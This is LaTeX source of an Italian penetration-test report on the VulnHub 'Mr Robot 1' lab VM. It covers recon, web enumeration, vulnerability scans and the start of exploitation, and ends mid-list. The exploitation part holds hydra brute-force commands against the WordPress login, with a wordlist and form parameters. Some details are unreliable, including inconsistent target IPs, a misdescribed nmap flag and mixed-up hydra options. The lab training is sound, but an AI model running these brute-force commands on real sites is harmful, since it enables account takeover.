@@ -1,0 +1,764 @@
+\section{Introduzione}
+Il \textbf{Penetration Testing} è un'attività operativa finalizzata a verificare e valutare la sicurezza di un sistema informatico o di una rete. Rappresenta la forma più incisiva di assessment della sicurezza, poiché utilizza tecniche offensive e metodologie strutturate per identificare debolezze e vulnerabilità dell'asset esaminato. L'approccio adottato dal tester simula il comportamento di un attaccante reale: assumendo la prospettiva di un soggetto malevolo, il Pentester mette in luce i vettori e gli elementi che potrebbero essere sfruttati per compromettere riservatezza, integrità o disponibilità dell'infrastruttura, con possibili impatti sull'organizzazione. Al termine delle attività, è responsabilità del \textbf{Pentester} documentare i risultati ottenuti e proporre contromisure pratiche e prioritarie per mitigare i rischi individuati e ridurre la superficie d'attacco.
+
+\subsection{Obiettivo del progetto}
+
+L'obiettivo di questo progetto è la realizzazione di un \textbf{Penetration Test} finalizzato a verificare la postura difensiva della macchina vulnerabile reperita su \textbf{VulnHub} (\textit{Mr Robot 1}): \url{https://www.vulnhub.com/entry/mr-robot-1,151/}.
+L'analisi si concentra esclusivamente sulla macchina virtuale identificata con il nome \textbf{Mr Robot 1} e viene condotta in modo tale da rendere l'intero processo replicabile da un altro analista.
+Lo scopo primario del test è individuare le vulnerabilità presenti sulla macchina e, dove possibile e in modo controllato ed etico, sfruttarle per valutarne l'effettiva esposizione e l'impatto sulla sicurezza dell'asset. A valle delle attività verrà prodotto un \textbf{Penetration Testing Report} contenente risultati, evidenze e raccomandazioni tecniche per la mitigazione dei rischi riscontrati.
+\begin{itemize}
+    \item \textbf{Tipo di test:} Black-box (nessuna informazione preliminare fornita sull'asset).
+    \item \textbf{Scope:} Limitato esclusivamente alla macchina virtuale \textit{Mr Robot 1} pubblicata su VulnHub.
+    \item \textbf{Deliverable:} Penetration Testing Report completo e replicabile.
+\end{itemize}
+L'attività è organizzata seguendo le consuete procedure adottate da un Penetration Tester etico; le fasi previste sono le seguenti:
+\begin{enumerate}
+    \item \textbf{Target Scoping}
+    \item \textbf{Information Gathering e Target Discovery}
+    \item \textbf{Enumerazione del target e Port Scanning}
+    \item \textbf{Vulnerability Mapping}
+    \item \textbf{Target Exploitation}
+    \item \textbf{Post-Exploitation}
+\end{enumerate}
+Per i fini di questo progetto la fase di \textbf{Target Scoping} viene omessa, poiché l'ambito operativo è stato previamente circoscritto alla sola macchina disponibile su VulnHub. Tutte le altre fasi saranno documentate dettagliatamente nel report finale, con evidenze, comandi eseguiti, output significativi e raccomandazioni tecniche per garantire la ripetibilità e la trasparenza del processo.
+\newpage
+
+\subsection{Mr-Robot: 1 -- Asset da analizzare}
+L'asset analizzato è una macchina virtuale vulnerabile rilasciata su \textbf{VulnHub} con il nome \textbf{Mr-Robot: 1}. La macchina è stata pubblicata il \textbf{28 giugno 2016} dall'autore \textbf{Leon Johnson} ed è stata ideata ispirandosi alla serie televisiva \emph{Mr. Robot}. Il pacchetto fornito è in formato OVA per VirtualBox ed il sistema operativo di base è \texttt{Linux} con una dimensione del file di circa \textasciitilde704\,MB.
+\\
+La macchina è chiaramente ispirata alla serie televisiva \emph{Mr. Robot}: questa scelta tematica guida sia la narrazione della challenge sia alcuni meccanismi di gioco (es. più livelli/flag, cenni a strumenti e scenari realistici di compromissione). La serie segue le vicende di Elliot Alderson - un ingegnere della sicurezza e hacker - che viene coinvolto in operazioni di hacktivism con il gruppo fsociety; molti elementi della serie (hacktivism, attacchi su infrastrutture aziendali, uso di tecniche reali di intrusione e social engineering) costituiscono il contesto culturale e tecnico al quale la VM si riallaccia.
+\\
+Esiste una corrispondenza pratica tra il contenuto della VM e la rappresentazione tecnica della serie. \emph{Mr. Robot} è nota per l'accuratezza tecnica nel mostrare metodologie e strumenti reali usati nel mondo della sicurezza offensiva (inclusi strumenti di penetration testing e tecniche di compromissione), e questo approccio alla 'realismo tecnico' viene adottato anche nella VM ispirate alla serie: l'obiettivo è offrire scenari credibili che allenino procedure di information gathering, enumerazione, sfruttamento e post-exploitation. Per questo motivo la VM sfrutta elementi tipici (configurazioni di rete replicabili, punti di ingresso multipli, e flag dislocati).
+\noindent\textbf{Riferimento:} Pagina della release su VulnHub e relativo readme. \url{https://www.vulnhub.com/entry/mr-robot-1,151/}
+
+\subsection{Kali Linux -- Macchina attaccante}
+La macchina utilizzata come attacker è \textbf{Kali Linux}. Questa distribuzione, basata su Debian, è specificamente pensata per attività di informatica forense e per la sicurezza informatica: consente di esaminare macchine vulnerabili al fine di identificare, preservare, recuperare, analizzare e presentare informazioni di interesse, nonché di individuare e risolvere problematiche legate a vulnerabilità di sicurezza.
+Kali offre un ampio insieme di strumenti (tool) per svolgere tutte le fasi del penetration test, dal port scanning alla ricerca e sfruttamento di vulnerabilità, fino al cracking di password e all'analisi post-exploit. Grazie a questa dotazione, è possibile eseguire attacchi etici sia manuali sia automatizzati in modo efficiente e ripetibile, mantenendo al contempo la possibilità di raccogliere evidenze e log utili per il report finale.
+
+\subsection{Ambiente operativo}
+
+Per eseguire l'attività di Penetration Testing è stato predisposto un laboratorio virtuale basato su \textbf{Oracle VirtualBox (v6.1)}. Nell'ambiente sono state avviate le seguenti macchine virtuali:
+
+\begin{enumerate}
+    \item \textbf{Kali Linux} (macchina attaccante) — configurata come workstation di analisi e sfruttamento;
+    \item \textbf{Mr-Robot: 1} (macchina target) — macchina vulnerabile scaricata da VulnHub.
+\end{enumerate}
+
+Le due VM sono connesse ad una rete virtuale locale creata in VirtualBox con modalità \texttt{NAT} (nome della rete: \texttt{Corso}). Per esigenze di ripetibilità del laboratorio, la macchina Kali è stata configurata con un indirizzo IP statico; il target invece è stato lasciato ottenere un indirizzo tramite DHCP come previsto dalla configurazione originale della VM.
+
+\paragraph{Configurazione IP:}
+\begin{itemize}
+    \item \textbf{Kali Linux}: \texttt{10.0.2.4/24}
+    \item \textbf{Mr-Robot: 1}: indirizzo ottenuto in fase di avvio \texttt{10.2.0.5/24}
+\end{itemize}
+
+\noindent Si noti che l'indirizzo IP del target potrebbe variare se la macchina viene riavviata o se la configurazione di rete dell'host cambia; pertanto, prima di iniziare le fasi di discovery è buona pratica verificare gli indirizzi effettivi con i comandi di seguito riportati.
+
+\paragraph{Comandi e strumenti impiegati per la rilevazione della rete}
+\begin{verbatim}
+# su Kali (verifica indirizzo locale)
+ip addr show
+
+# scoperta dei host attivi nella subnet
+nmap 10.0.2.0/24
+
+# interrogazione diretta del target (porta/servizi)
+nmap -sC -sV -p- 10.0.2.5
+\end{verbatim}
+\begin{figure}[!ht]
+    \centering
+  	\includegraphics[scale=0.2]{img/Topologia.png}
+    \caption{Topologia  \label{fig:topologia}}
+\end{figure}
+\noindent La figura \ref{fig:topologia} mostra la topologia di rete del laboratorio: l'host (macchina fisica) esegue VirtualBox che ospita le VM Kali e Mr-Robot:1, entrambe collegate alla rete virtuale \texttt{Corso} in modalità NAT. Nella figura è evidenziato l'indirizzo statico assegnato a Kali (\texttt{10.0.2.4}) e l'indirizzo ottenuto dal target (\texttt{10.0.2.5}), così come il percorso del traffico verso l'esterno tramite il gateway virtuale.
+\\Gran parte degli strumenti utilizzati per lo svolgimento del penetration test sono preinstallati su \textbf{Kali Linux}. Qualsiasi tool non presente nella distribuzione standard è stato installato manualmente per eseguire al meglio l'attività.
+
+\subsection{Information Gathering e Target Discovery}
+
+In questa fase vengono effettuate le analisi preliminari volte a individuare la macchina target all'interno della rete e a raccogliere informazioni utili per le fasi successive del penetration test. Lo scopo è costruire un profilo dell'asset (indirizzo IP, servizi esposti, sistema operativo presunto).
+
+Nel caso in esame la VM target è una macchina vulnerabile ''by-design'': le informazioni fornite dall'autore sono pertanto limitate. L'unica indicazione nota a priori è che il sistema operativo è \texttt{Linux} e che target e attacker si trovano sulla stessa rete virtuale. Per ottenere l'indirizzo IP del target e confermare la sua presenza nella rete sono stati usati strumenti di discovery come \texttt{netdiscover}, \texttt{nmap} e comandi di verifica base come \texttt{ping}.
+
+\paragraph{Scansione ARP con \texttt{netdiscover}}
+Per individuare gli host attivi nella subnet abbiamo lanciato:
+\begin{lstlisting}[language=bash]
+# netdiscover -r 10.0.2.0/24
+\end{lstlisting}
+La figura seguente riporta l'output del comando: sono stati osservati pacchetti ARP (req/rep) da parte di 4 host all'interno della rete \texttt{10.0.2.0/24}. Per ciascun host vengono mostrate informazioni quali IP, MAC address e vendor/hostname. Dall'analisi iniziale è emersa l'ipotesi che il target corrisponda a \texttt{10.0.2.5}, poiché gli altri indirizzi risultano noti o riconoscibili come elementi dell'infrastruttura host/virtualbox.  
+\begin{figure}[!ht]
+    \centering 
+    \includegraphics[scale=0.8]{img/netdiscover.png}
+    \caption{Output di \texttt{netdiscover} su \texttt{10.0.2.0/24}.}
+\end{figure}
+
+\paragraph{Ping e verifica raggiungibilità}
+Per verificare che l'host fosse effettivamente raggiungibile e rispondesse a richieste ICMP si è eseguito:
+
+\begin{lstlisting}[language=bash]
+    # ping -c 5 10.0.2.5
+\end{lstlisting}
+
+\begin{figure}[ht]
+    \centering
+    \includegraphics[scale=1]{img/ping-c MrRobot.png}
+    \caption{Risultato del comando \texttt{ping} verso \texttt{10.0.2.5}}
+    \label{fig:ping}
+\end{figure}
+Dalla figura \ref{fig:ping} notiamo che l'host ha risposto a tutte le richieste (5 echo-reply ricevuti), confermando la raggiungibilità su rete.  
+\newpage
+\paragraph{Scansione host attivi con \texttt{nmap}}
+Per ottenere una panoramica degli host attivi nella subnet e dei relativi servizi abbiamo eseguito uno sweep di rete con \texttt{nmap} (nota: l'opzione \texttt{-sP} è deprecata nelle versioni recenti di \texttt{nmap}; quindi, si utilizza \texttt{-sN} per il ping scan):
+\begin{lstlisting}[language=bash]
+# nmap -sN 10.0.2.0/24
+\end{lstlisting}
+
+\begin{figure}[!ht]
+    \centering
+    \includegraphics[scale=0.5]{img/nmap-sN.png}
+    \caption{Risultato del ping-scan (\texttt{nmap -sP}) sulla subnet}
+    \label{fig:nmap-sn}
+\end{figure}
+
+L'output della figura \ref{fig:nmap-sn} ha fornito informazioni aggiuntive sugli host attivi nella subnet; incrociando tali dati con i risultati di \texttt{netdiscover} (MAC address e vendor) abbiamo identificato \texttt{10.0.2.5} come il probabile indirizzo della macchina \textit{Mr-Robot:1}. Gli altri host, sulla base di indirizzi/porte e vendor noti, sono stati scartati come candidati per il target dell'analisi. Verifiche addizionali sui banner dei servizi hanno successivamente affermato questa identificazione.
+
+\paragraph{Rilevamento del sistema operativo}
+Per ottenere indicazioni sul sistema operativo abbiamo eseguito uno scan di fingerprinting con \texttt{nmap}. Poiché l'opzione di OS detection richiede privilegi elevati, il comando è stato eseguito come utente root:
+\begin{lstlisting}[language=bash]
+# sudo nmap -O --osscan-guess 10.0.2.5
+\end{lstlisting}
+
+\begin{figure}[ht]
+    \centering
+    \includegraphics[scale=0.8]{img/nmapOS.png}
+    \caption{Output di \texttt{nmap -O} con l'ipotesi di SO per \texttt{10.0.2.5}.}
+    \label{fig:nmapOS}
+\end{figure}
+
+Dall'output ottenuto (\autoref{fig:nmapOS}) emerge che l'host è Linux-based e che l'identificazione del kernel suggerisce una versione compresa indicativamente nel range \texttt{3.10} -- \texttt{4.4}. 
+\\
+Attraverso le attività di discovery e fingerprinting sopra descritte abbiamo:
+\begin{itemize}
+    \item individuato l'indirizzo IP del target: \texttt{10.0.2.5/24};
+    \item verificato la raggiungibilità via ICMP;
+    \item ottenuto informazioni preliminari sul sistema operativo (Linux, kernel stimato 3.10--4.4);
+    \item raccolto i dati necessari per passare alla fase di enumerazione dei servizi e di port scanning approfondito.
+\end{itemize}
+
+Tutti i comandi e le evidenze (output, screenshot e file di scansione) sono inclusi nel materiale allegato per garantire la riproducibilità dell'analisi.
+ 
+\section{Enumerating Target e Port Scanning}
+Dopo aver ricavato l'indirizzo IP e confermato la raggiungibilità della macchina target, si è proceduto con una scansione più approfondita finalizzata a identificare le porte aperte e i servizi in esecuzione. Le informazioni ottenute in questa fase saranno impiegate nelle successive attività di mappatura delle vulnerabilità e di sfruttamento.
+
+È opportuno precisare che l'asset analizzato è la macchina target non rappresenta un servizio pubblico esposto su Internet, l'enumerazione è stata condotta in modalità \emph{attiva} in quanto la macchina target non espone servizi pubblicamente sul Web.
+
+\subsection{Port Scanning}
+In questa fase si effettua una scansione delle porte TCP e UDP relative alla macchina target per identificare servizi attivi. Per effettuare tale operazione sono stati utilizzati diversi strumenti, quale nmap, unicornscan e masscan, per ottenere un'affigabilità maggiore. Per quanto riguarda la scansione relativa alle porte TCP è stato usato nmap con una scansione sulle 65535 (opzione '-p-') e version detection (opzione '-sV'), si esegue il seguente comando:
+\begin{lstlisting}[language=bash]
+# nmap -sV -p- 10.0.2.5
+\end{lstlisting}
+
+Una volta terminata la scansione l'output del comando verrà mostrato all'interno del terminale.
+
+\begin{figure}[!ht]
+    \centering
+    \includegraphics[scale=0.8]{img/nmap_porte.png}
+    \caption{Output delle porte aperte della macchina \texttt{10.0.2.5}}
+    \label{fig:nmap_porte}
+\end{figure}
+
+La Figura seguente (\autoref{fig:nmap_porte}) mostra la lista delle porte aperte e chiuse individuate da nmap con i relativi servizi. Le porte TCP individuate sono: 22, 80, 443; tra cui l'unica chiusa è la porta 22 trattandosi di un ssh;
+Le restanti porte che non sono mostrate sono filtrate. 
+
+Successivamente si è eseguita una scansione tramite masscan, uno strumento di scansione utilizzato per identificare le porte TCP attive da approfondire con analisi più dettagliate.
+
+
+
+Per quanto riguarda la scansione relativa alle porte UDP utilizzeremo un tool chiamato unicornscan. Lanceremo il seguente comando: 
+
+\begin{lstlisting}[language=bash]
+# unicornscan -mU -Iv 10.0.2.5:1-65535 -r300 
+\end{lstlisting}
+
+il comando -mU indica la modalità di scansione UDP, -Iv è la combinazione di immediate mode e verbose e indica un risultato immediato man mano che li trova con abilitato un output dettagliato, mentre -r300 definisce la velocità di invio dei pacchetti, ovvero 300 pacchetti al secondo 
+
+\begin{figure}[!ht]
+    \centering
+    \includegraphics[scale=0.8]{img/unicorn_UDP.png}
+    \caption{scansione delle porte UDP}
+    \label{fig:nmap_porte_UDP}
+\end{figure}
+
+Il seguente risultato mostrato in \autoref{fig:nmap_porte_UDP} ci mostra alcuna porta UDP aperta per la macchina 10.0.2.5 
+
+\subsection{Analisi dei servizi attivi}
+Una volta determinate le porte attive si procede a determinare i servizi messi a disposizione dalla macchina target. Si utilizza sempre nmap, lanciando il seguente comando: 
+\begin{lstlisting}[language=bash]
+    #nmap -sV -A -p- 10.0.2.5
+\end{lstlisting}
+
+In questo comando abbiamo usato:
+\begin{itemize}
+    \item \textbf{-sV:} abilita la "version detection", cioè Nmap cerca di identificare la versione esatta dei servizi in ascolto sulle porte aperte, non solo se la porta è aperta o chiusa.
+    \item \textbf{-A:} attiva una scansione aggressiva che include, oltre alla rilevazione versione (-sV), anche il riconoscimento del sistema operativo (OS detection), lo script scanning (NSE scripts) e il traceroute.
+    \item \textbf{-p-:} indica di scansionare tutte le porte TCP, cioè tutte le porte da 1 a 65535, invece che solo le 1000 porte più comuni.
+\end{itemize}
+
+\begin{figure}[H]
+    \centering
+	\includegraphics[scale=0.75]{img/nmap_servizi_porte.png}
+    \caption{scansione completa di tutte le porte della macchina \texttt{10.0.2.5}}
+    \label{fig:nmap_servizi_porte}
+\end{figure} 
+Dal seguente risultato (\autoref{fig:nmap_servizi_porte}) della scansione si possono notare i vari servizi associati alle porte TCP aperte, in particolare si determinano i seguenti servizi:
+\begin{enumerate}
+    \item \textbf{ssh} sulla porta 22, ssh offre agli utenti, in particolare agli amministratori di sistema, un modo sicuro per accedere a un computer su una rete non protetta. SSH si riferisce anche alla suite di utilità che implementano il protocollo SSH. Secure Shell fornisce una forte autenticazione tramite password e autenticazione con chiave pubblica , nonché comunicazioni di dati crittografate tra due computer che si connettono su una rete aperta, come Internet. Oltre a fornire una crittografia avanzata, SSH è ampiamente utilizzato dagli amministratori di rete per gestire sistemi e applicazioni in remoto, consentendo loro di accedere a un altro computer su una rete, eseguire comandi e spostare file da un computer all'altro.
+    \item \textbf{http} sulle porte 80, 443, http è un protocollo a livello applicativo usato per la trasmissione d'Informazione sul web ovvero in un'architettura tipica client-server. Sulla porta 443 è abilitato il servizio per garantire una connessione HTTPS con un web server.
+\end{enumerate}
+Per effettuare l'enumerazione degli utenti, si può utilizzare un tool chiamato enum4linux. Tale strumento permette di effettuare operazioni di enumeration su host Windows-based.
+
+Tramite il comando rispettivo - e specificando l'opzione "-a" che permette di effettuare una scansione completa - lanciamo:
+
+\begin{lstlisting}[language=bash]
+# enum4linux -a 10.0.2.5
+\end{lstlisting}
+
+Il risultato di enum4linux riporta alcuna informazione che possa aiutare nel nostro lavoro (\autoref{fig:enum4linux}).
+
+\begin{figure}[H]
+    \centering
+	\includegraphics[scale=0.5]{img/enum4linux.png}
+    \caption{risultato enumerazione utenti via enum4linux}
+    \label{fig:enum4linux}
+\end{figure} 
+
+\subsubsection{HTTP/HTTPS}
+Dall'enumerazione delle porte si osserva che la macchina target ha un web server in ascolto sulla porta 80 e sulla porta 443 (HTTPS). Collegandosi all'indirizzo IP tramite un normale browser web, si accede a una pagina che non presenta un titolo specifico. Nella struttura del sito sono presenti diverse directory e file standard.
+
+Tra i reperti importanti rilevati durante l'esplorazione del sito vi è la presenza di file come "key-1-of-3.txt" e un dizionario "fsocity.dic" usato per attacchi di brute-force. Inoltre, viene individuata una directory "admin" e altre risorse web che potrebbero rivelarsi utili durante le fasi successive del penetration test.
+
+\begin{figure}[H]
+    \centering
+	\includegraphics[scale=0.5]{img/Home.png}
+    \caption{risultato ricerca web \texttt{http://10.0.2.5:80}}
+    \label{fig:homepage}
+\end{figure} 
+  	 
+Mentre andando ad interrogare la macchina sulla porta 443 notiamo che non fornisce alcuna pagina web accessibile, quindi la parte HTTPS non è attiva o al più non configurata per mostrare contenuti
+
+\begin{figure}[H]
+    \centering
+	\includegraphics[scale=0.5]{img/Home443.png}
+    \caption{risultato ricerca web \texttt{http://10.0.2.5:443}}
+    \label{fig:homepage443}
+\end{figure} 
+
+Successivamente, per estrarre informazioni sul sito web, è stato utilizzato il tool \textbf{WhatWeb}, che identifica le tecnologie web sottostanti, come sistemi di gestione dei contenuti, piattaforme di blogging, librerie JavaScript e server web.
+
+Il comando viene utlizzato con la seguente sintassi: 
+\begin{lstlisting}[language=bash]
+ whatweb http://10.0.2.5:80
+\end{lstlisting}
+
+\begin{figure}[H]
+    \centering
+	\includegraphics[scale=0.75]{img/whatweb.png}
+    \caption{risultato scansione whatweb}
+    \label{fig:whatweb}
+\end{figure} 
+Dai seguenti report mostrati in \autoref{fig:whatweb} si ricavano tutte le informazioni relative agli URLs esaminati. Andandoli ad esaminare, l'URL http://10.0.2.5:80 ha identificato il server Apache HTTP rilevando la presenza di Apache, mentre riguardo l'URL http://10.0.2.5:443 whatweb non è riuscito a rilevare tecnologie web attive, tantomeno è stata fornita una pagina accessibile.
+
+In seguito sono stati utilizzati dei tool di directory scanning per determinare eventuali directory accessibili dal web server. È stato utilizzato il tool \textbf{dirb},  \textbf{wpscan} per ottenere maggiori informazioni e ricercare eventuali cartelle/directory accessibili. È stato usato il seguente comando :
+
+\begin{lstlisting}
+# dirb http://10.0.2.5 -w
+\end{lstlisting}
+
+\begin{figure}[H]
+    \centering
+	\includegraphics[scale=0.65]{img/dirb1.png}
+    \caption{risultato scansione dirb su \textbf{10.0.2.5}}
+    \label{fig:dirb}
+\end{figure}
+
+Eseguendo la scansione con dirb sono stati ottenuti i risultati riguardanti sottodirectory della web application, alle quali si può accedere e cercare di rilevare informazioni importanti le directory rilevate sono:
+\begin{itemize}
+    \item https://10.0.2.5/admin/,
+    \item https://10.0.2.5/intro/,
+    \item https://10.0.2.5/login,
+    \item https://10.0.2.5/wp-login/,
+    \item https://10.0.2.5/icons/
+\end{itemize}
+
+Inoltre, è stato rilevato il seguente file accessibile via web:
+ https://10.0.2.5/robots.txt
+\\
+
+Eseguendo il comando :
+\begin{lstlisting}
+# dirb https://10.0.2.5 /usr/share/wordlists/dirb/common.txt
+\end{lstlisting}
+Si procede a lanciare un'altra scansione con dirb sull'url http://10.0.2.5 
+
+La scansione ha rilevato un file interessante che si trova al seguente path: 
+\begin{enumerate}
+    \item https://10.0.2.5:80/robots.txt 
+    \item https://10.0.2.5:80/robot
+\end{enumerate}
+
+Per avere maggior informazioni sulle directory sono stati utilizzati altri tool come Nikto2, gobuster e nmap.
+\\
+Riguardo al tool nikto sono state effettuate due scansioni: una sul web server in ascolto sulla porta 80 e l'altra sulla porta 443.
+È stato eseguito il seguente comando:
+
+\begin{lstlisting}
+# nikto -h http://...:port
+\end{lstlisting}
+
+\begin{figure}
+    \centering
+    \includegraphics[scale=0.3]{img/nikto2.png}
+    \includegraphics[scale=0.31]{img/nikto80.png}
+\end{figure}
+
+I risultati avuti dal tool nikto ci hanno dato informazioni su una versione di PHP usata, quale 5.5.29, oltre all'uso di wordpress.
+
+Successivamente, è stato utilizzato \textbf{gobuster}, un tool che permette sempre di enumerare file e directory in uso sul sito web. Quindi è stato lanciato il seguente comando: 
+\begin{lstlisting}[language=bash]
+    #gobuster dir -u http://10.0.2.5 -w 
+    /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt
+\end{lstlisting}
+
+Il comando sopra citato enumera tutti i file utilizzando la wordlist presente in kali nella cartella dirbuster.
+
+\begin{figure}[H]
+   \centering 
+   \includegraphics[scale=0.75]{img/gobuster_dir.png}
+   \label{fig:gobuster}
+\end{figure}
+Il risultato che possiamo osservare in \autoref{fig:gobuster} ci mostra i vari file e directory accessibili che ha enumerato, ma non è riuscito a trovare nulla in più di quello che è stato enumerato utilizzando gli altri tool.
+Si esegue - a questo punto - il comando per poter aprire il file robots.txt. Tramite il comando:
+\begin{lstlisting}[language=bash]
+    #curl http://10.0.2.5/robots.txt
+\end{lstlisting}
+otteniamo il seguente risultato:
+\begin{figure} [H]
+    \centering
+    \includegraphics[scale=0.85]{img/curl_robots.png}
+    \caption{file robots.txt}
+    \label{fig:culr_res}
+\end{figure}
+
+ Come possiamo notare dal risultato che viene mostrato in \autoref{fig:culr_res}, il file robots.txt contiene due ulteriori file interessanti, tra cui una chiave su tre in un file formato testuale. Potremmo utilizzare questa informazione nei processi successivi. 
+\section{Vulnerability Mapping}
+Rappresenta il processo di identificazione ed analisi dei problemi di sicurezza in un'organizzazione target. Permette di analizzare i controlli di sicurezza di un'infrastruttura IT rispetto a vulnerabilità note. Durante questa fase andremo a scoprire vulnerabilità effettuando una serie di scansioni automatizzate.
+
+Verrà effettuata una scansione delle vulnerabilità con Nessus, ZAP e Joomscan.
+Data la presenza di indirizzi WordPress, verrà eseguita anche una scansione WordPress tramite il comando wpscan.
+Successivamente - con vari strumenti - verrà effettuata anche una scansione delle web application che nel nostro caso risulterà essere fondamentale.
+
+\subsection{Nessus}
+È stato usato Tenable Nessus, ovvero un tool di vulnerability scanning moltoche permette di effettuare scansioni su singole macchine target oppure su intere porzioni di rete.
+Per la scansione effettuata è stata scelta la modalità Advanced Scan ed è stato settato l'indirizzo del target "10.0.2.5".
+
+\begin{figure}[H]
+    \centering
+    \includegraphics[scale=0.6]{img/nessus_0.png}
+    \caption{Creazione di un nuovo scan}
+    \label{fig:nessus0}
+\end{figure}
+
+Successivamente è stata creata una nuova tipologia di scansione con la modalità  Web Application Test su indirizzo 10.0.2.5, settando lo scan su tutte le porte che si trova nella sezione discovery e, infine, nella sezione di assesment, è stata impostata la scansione complessa (complex) per tutte le vulnerabilità web.
+
+\begin{figure}[!ht]
+    \centering 
+    \includegraphics[scale=0.3]{img/nessus_1.png}    
+    \includegraphics[scale=0.3]{img/nessus_2.png}
+\end{figure}
+
+I risultati riportati dalla scansione sono molto simili a quelli ottenuti con OpenVas, ma in particolare sono stare rilevate più informazioni. 
+Le scansioni eseguite sono durate più di 2 ore, ed hanno rilevato 16 vulnerabilità critiche, 6 a grado alto, 2 con grado medio e 2 con grado basso ed ha determinato 41 informazioni relative all'asset scansionato sia nella modalità di scansione Advanced Scan che Web Application Test.
+
+\begin{figure} [H]
+    \centering \includegraphics[scale=0.5]{img/nessus_res1.png}
+    \caption{Risultati ottenuti da Advanced Scan}
+    \label{fig:nessus_AS}
+\end{figure}
+ 
+\begin{figure}[H]
+    \centering
+    \includegraphics[scale=0.5]{img/nessus_res1.png}
+    \caption{risultati ottenuti da Web ApplicationTest}
+    \label{fig:nessusres}
+\end{figure}
+
+Qui vengono mostrate le principali vulnerabilità riscontrate:
+\begin{figure}[H]
+    \centering
+    \includegraphics[scale=0.5]{img/nessus_vuln.png}
+    \caption{Risultati ottenuti da Nessus}
+    \label{fig:nessusvuln}
+\end{figure}
+
+I risultati ottenuti (\autoref{fig:nessusvuln}) ci mostrano grande criticità inerente alla versione di PHP, ma sono state evidenziate anche un largo numero di falle WordPress, fornendo quindi prezione informazioni per la fase di attacco. 
+
+\subsection{wpscan}
+wpscan è un tool che permette di verificare se ci siano vulnerabilità specifiche di WordPress.
+
+per avviarlo è stato eseguito il comando:
+
+\begin{lstlisting}[language=bash]
+    #wpscan --url http://10.0.2.5/ --enumerate u, ap 
+\end{lstlisting}
+
+dove ci aspettiamo un'enumerazione di utenti (u) e di plugin (ap).
+
+\begin{figure} [H]
+    \centering
+    \includegraphics[scale=0.3]{img/wpscan_enum_u.png}
+    \includegraphics[scale=0.35]{img/wpscan_enum_u_ap.png}
+    \caption{risultati ottenuti da wpscan}
+    \label{fig:wpscan_res}
+\end{figure}
+
+Dai risultati ottenuti, non riceviamo alcuna lista di utenti e plugin. Viene, piuttosto, evidenziato il file robots.txt.
+
+\subsection{Joomscan}
+JoomScan è uno tool open source sviluppato sempre dall'OWASP per effettuare scansioni automatizzate di siti web basati su Joomla CMS. Per avviarlo basta eseguire il comando \textsc{joomscan}.
+
+\begin{figure}[H]
+    \centering
+    \includegraphics[scale=0.5]{img/joomscan_rep.png}
+    \caption{Report joomscan}
+    \label{fig:joomscan_rep}
+\end{figure}
+
+Come possiamo notare in \autoref{fig:joomscan_rep}, i risultati ottenuti non riportano alcuna informazione aggiuntiva a quelle già ottenute.
+
+\subsection{ZAP}
+OWASP ZAP è uno strumento open-source sviluppato dal progetto OWASP
+(Open Web Application Security Project) per testare la sicurezza delle applicazioni
+web. Ha lo scopo di effettuare scansioni web-based. Per eseguirlo basta installarlo e avviare il comando \textsc{zaproxy}. 
+
+\begin{figure} [H]
+    \centering
+    \includegraphics[scale=0.5]{img/zap_home.png}
+    \caption{homepage di OWASP ZAP}
+    \label{fig:zaphome}
+\end{figure}
+
+Una volta inseriti le informazioni come in \autoref{fig:zaphome}, avviamo la scannerizzazione. 
+
+\begin{figure} [H]
+    \centering
+    \includegraphics[scale=0.3]{img/zap_res1.png}
+    \includegraphics[scale=0.3]{img/zap_res2.png}
+    \caption{Output della scannerizzazione via \texttt{OWASP ZAP}}
+    \label{fig:zap_res}
+\end{figure}
+
+I risultati che notiamo in \autoref{fig:zap_res} sono scarsi rispetto ai tool precedenti, ma riportano vulnerabilità medio/basse, con rispettiva descrizione, soluzione e identificativo CWE.
+
+\section{Target Exploitation}
+Durante questa fase sono stati eseguiti attacchi mirati volti a sfruttare le vulnerabilità identificate nelle fasi precedenti del processo di penetration testing. L'obiettivo principale è stato ottenere il controllo della macchina target, attraverso l'accesso remoto via shell. Per raggiungere questo scopo, sono state impiegate sia tecniche automatiche, tramite exploit di Metasploit, sia metodi manuali, come l'upload e l'attivazione di shell PHP reverse. Contestualmente, questa fase ha permesso di raccogliere informazioni aggiuntive sull'asset analizzato e sui sistemi interni, al fine di evidenziare ulteriori potenziali vulnerabilità.
+
+Non avendo ottenuto alcuna lista di utenti o password sfruttando wpscan, proviamo ad analizzare il file robots.txt e usufruire dei file che ci mette a disposione, in particolare fsocity.dic.
+Scaricando il file, e osservandolo rapidamente ci si rende conto che contiene un numero elevato di parole, di cui alcune duplicate. 
+\begin{figure}[H]
+    \centering
+    \includegraphics[scale=0.75]{img/cat_fsocity.png}
+    \caption{lettura del file fsocity}
+    \label{fig:fsocity}
+\end{figure}
+
+Creiamo una copia del file con all'interno parole uniche, così da ridurre i tempi di esecuzione tramire il comando:
+\begin{lstlisting} [language=bash]
+    #sort fsocity.dic | uniq > fsocity_filtered.dic
+\end{lstlisting}
+
+\begin{figure}[H]
+    \centering
+    \includegraphics[scale=1]{img/fsocity_filtered.png}
+    \caption{Filtraggio del file fsocity}
+    \label{fig:fsocity_filtered}
+\end{figure}
+Utilizziamo il file mostrato in \autoref{fig:fsocity_filtered} per eseguire il comando che ci aiuta ad ottenere le credenziali wordpress. 
+Utilizziamo quindi hydra, unn tool che ci permette di fare bruteforcing. seguiamo quindi:
+\begin{lstlisting}[language=bash]
+    #hydra -L fsocity_filtered.dic -p something 10.0.2.5 http-post-form 
+    '/wp-login.php:log=^USER^&pwd=^PASS^&wp-submit=Log+In:F=username not valid'
+\end{lstlisting}
+per ottenere il nome utente. 
+
+\begin{figure} [H]
+    \centering
+    \includegraphics[scale=0.75]{img/hydra_user.png}
+    \caption{Ottenimento di un nome utente}
+    \label{fig:hydrauser}
+\end{figure}
+Dal risultato ottenuto in \autoref{fig:hydrauser} notiamo che è stato trovato il nome utente. Una volta ottenuto il nome utente, eseguiamo lo stesso comando, ma questa volta per ottenere la password. Eseguiamo quindi:
+\begin{lstlisting}[language=bash]
+    #hydra -L elliot -p  fsocity_filtered.dic 10.0.2.5 http-post-form 
+    '/wp-login.php:log=^USER^&pwd=^PASS^&wp-submit=Log+In:F=password not valid'
+\end{lstlisting}
+per ottenere la corrispettiva password. 
+
+Descrivendo i comandi:
+\begin{itemize}
+    \item \textbf{-L} Qui forzeremo brutamente l'accesso utilizzando la nostra lista fsocity\_filtered.dic
+    \item \textbf{-p} Qui forzeremo brutalmente la password,usando anche qui la nostra lista
